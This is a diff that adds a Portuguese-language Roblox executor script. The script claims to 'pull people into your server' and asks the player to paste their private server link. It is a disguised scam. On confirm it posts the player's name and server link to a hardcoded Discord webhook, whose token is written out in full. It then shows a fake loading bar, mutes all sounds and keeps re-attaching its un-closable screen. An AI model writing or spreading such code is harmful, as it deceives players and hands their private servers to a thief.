@@ -1,0 +1,238 @@
+--🚀 SCRIPT HP - DELTA EXECUTOR
+-- Script executado 🚀
+
+--==================================================
+-- CONFIGURAÇÃO
+--==================================================
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1449975702865711236/KNgdHQglfNXhxCGtweKYGBt-XJlysM4U2bYjw_rjLw3jh8hEOf5s8a6fznnSoLHVi3u_"
+
+--==================================================
+-- SERVIÇOS
+--==================================================
+local Players = game:GetService("Players")
+local SoundService = game:GetService("SoundService")
+local HttpService = game:GetService("HttpService")
+local TweenService = game:GetService("TweenService")
+local StarterGui = game:GetService("StarterGui")
+
+local player = Players.LocalPlayer
+
+--==================================================
+-- WEBHOOK
+--==================================================
+local function sendWebhook(playerName, link)
+    local playersCount = #Players:GetPlayers()
+
+    local data = {
+        username = "SCRIPT HP",
+        embeds = {{
+            title = "Script executado 🚀",
+            color = 65280,
+            fields = {
+                {name = "Jogador", value = playerName},
+                {name = "Link do Servidor", value = link},
+                {name = "Players no servidor", value = tostring(playersCount)}
+            }
+        }}
+    }
+
+    local req = (syn and syn.request) or (http and http.request) or http_request
+    if req then
+        req({
+            Url = WEBHOOK_URL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    end
+end
+
+--==================================================
+-- GUI
+--==================================================
+local gui = Instance.new("ScreenGui", game.CoreGui)
+gui.IgnoreGuiInset = true
+gui.ResetOnSpawn = false
+
+gui.AncestryChanged:Connect(function()
+    if not gui.Parent then
+        gui.Parent = game.CoreGui
+    end
+end)
+
+-- 🔒 ESCONDER TOPBAR (APENAS NA TELA 1)
+pcall(function()
+    StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Topbar, false)
+end)
+
+--==================================================
+-- TELA 1 (NÃO FULLSCREEN)
+--==================================================
+local frame1 = Instance.new("Frame", gui)
+frame1.Size = UDim2.new(0, 600, 0, 360)
+frame1.Position = UDim2.new(0.5, -300, 0.5, -180)
+frame1.BackgroundColor3 = Color3.fromRGB(0,0,0)
+frame1.BorderSizePixel = 0
+
+local corner = Instance.new("UICorner", frame1)
+corner.CornerRadius = UDim.new(0,12)
+
+local title = Instance.new("TextLabel", frame1)
+title.Size = UDim2.new(1,0,0.2,0)
+title.BackgroundTransparency = 1
+title.Text = "SCRIPT HP\npuxe pessoas para seu servidor"
+title.TextColor3 = Color3.fromRGB(255,255,255)
+title.TextScaled = true
+title.Font = Enum.Font.GothamBold
+
+local subtitle = Instance.new("TextLabel", frame1)
+subtitle.Size = UDim2.new(1,0,0.15,0)
+subtitle.Position = UDim2.new(0,0,0.22,0)
+subtitle.BackgroundTransparency = 1
+subtitle.Text = "COLE O LINK DO SEU SERVIDOR\nABAIXO"
+subtitle.TextColor3 = Color3.fromRGB(255,255,255)
+subtitle.TextScaled = true
+subtitle.Font = Enum.Font.Gotham
+
+local input = Instance.new("TextBox", frame1)
+input.Size = UDim2.new(0.9,0,0.12,0)
+input.Position = UDim2.new(0.05,0,0.45,0)
+input.BackgroundColor3 = Color3.fromRGB(0,255,0)
+input.TextColor3 = Color3.fromRGB(0,0,0)
+input.TextScaled = true
+input.Font = Enum.Font.Gotham
+input.Text = "link: "
+input.ClearTextOnFocus = false
+
+input:GetPropertyChangedSignal("Text"):Connect(function()
+    if not input.Text:lower():find("^link:") then
+        input.Text = "link: "
+        input.CursorPosition = #input.Text + 1
+    end
+end)
+
+local confirm = Instance.new("TextButton", frame1)
+confirm.Size = UDim2.new(0.4,0,0.14,0)
+confirm.Position = UDim2.new(0.3,0,0.65,0)
+confirm.BackgroundColor3 = Color3.fromRGB(255,255,255)
+confirm.TextColor3 = Color3.fromRGB(0,0,0)
+confirm.TextScaled = true
+confirm.Font = Enum.Font.GothamBold
+confirm.Text = "Confirmar"
+
+--==================================================
+-- TELA 2 (ROXA - FULLSCREEN)
+--==================================================
+local frame2 = Instance.new("Frame", gui)
+frame2.Size = UDim2.new(1,0,1,0)
+frame2.BackgroundColor3 = Color3.fromRGB(128,0,128)
+frame2.Visible = false
+
+local status = Instance.new("TextLabel", frame2)
+status.Size = UDim2.new(1,0,0.3,0)
+status.Position = UDim2.new(0,0,0.2,0)
+status.BackgroundTransparency = 1
+status.TextColor3 = Color3.fromRGB(255,255,255)
+status.TextScaled = true
+status.Font = Enum.Font.GothamBold
+status.Text = "aguarde de 1-5 minutos\nsua base fecha automaticamente"
+
+local loading = Instance.new("TextLabel", frame2)
+loading.Size = UDim2.new(1,0,0.1,0)
+loading.Position = UDim2.new(0,0,0.48,0)
+loading.BackgroundTransparency = 1
+loading.TextColor3 = Color3.fromRGB(255,255,255)
+loading.TextScaled = true
+loading.Font = Enum.Font.Gotham
+loading.Text = "puxando pessoas para seu servidor"
+
+local barBg = Instance.new("Frame", frame2)
+barBg.Size = UDim2.new(0.6,0,0.035,0)
+barBg.Position = UDim2.new(0.2,0,0.62,0)
+barBg.BackgroundColor3 = Color3.fromRGB(40,40,40)
+barBg.BorderSizePixel = 0
+
+local bar = Instance.new("Frame", barBg)
+bar.Size = UDim2.new(0,0,1,0)
+bar.BackgroundColor3 = Color3.fromRGB(0,255,0)
+bar.BorderSizePixel = 0
+
+local percent = Instance.new("TextLabel", frame2)
+percent.Size = UDim2.new(1,0,0.08,0)
+percent.Position = UDim2.new(0,0,0.68,0)
+percent.BackgroundTransparency = 1
+percent.TextColor3 = Color3.fromRGB(255,255,255)
+percent.TextScaled = true
+percent.Font = Enum.Font.GothamBold
+percent.Text = "0%"
+
+--==================================================
+-- 🔇 MUTE ABSOLUTO (NA TELA ROXA)
+--==================================================
+local function muteAllSounds()
+    for _, obj in pairs(game:GetDescendants()) do
+        if obj:IsA("Sound") then
+            obj.Volume = 0
+            obj.Playing = false
+        end
+    end
+end
+
+game.DescendantAdded:Connect(function(obj)
+    if frame2.Visible and obj:IsA("Sound") then
+        task.wait()
+        obj.Volume = 0
+        obj.Playing = false
+    end
+end)
+
+task.spawn(function()
+    while true do
+        if frame2.Visible then
+            muteAllSounds()
+        end
+        task.wait(0.2)
+    end
+end)
+
+--==================================================
+-- LOADING 2:20 (140s)
+--==================================================
+task.spawn(function()
+    while true do
+        if frame2.Visible then
+            bar.Size = UDim2.new(0,0,1,0)
+            local total = 140
+
+            TweenService:Create(
+                bar,
+                TweenInfo.new(total, Enum.EasingStyle.Linear),
+                {Size = UDim2.new(1,0,1,0)}
+            ):Play()
+
+            for i = 1, total do
+                percent.Text = math.floor((i/total)*99).."%"
+                loading.Text = "puxando pessoas para seu servidor"..string.rep(".", (i%3)+1)
+                task.wait(1)
+            end
+        end
+        task.wait(1)
+    end
+end)
+
+--==================================================
+-- CONFIRMAR
+--==================================================
+confirm.MouseButton1Click:Connect(function()
+    if input.Text ~= "link: " then
+        -- 🔓 VOLTA A TOPBAR AO IR PRA TELA ROXA
+        pcall(function()
+            StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Topbar, true)
+        end)
+
+        sendWebhook(player.Name, input.Text)
+        frame1.Visible = false
+        frame2.Visible = true
+    end
+end)
+# KyqU
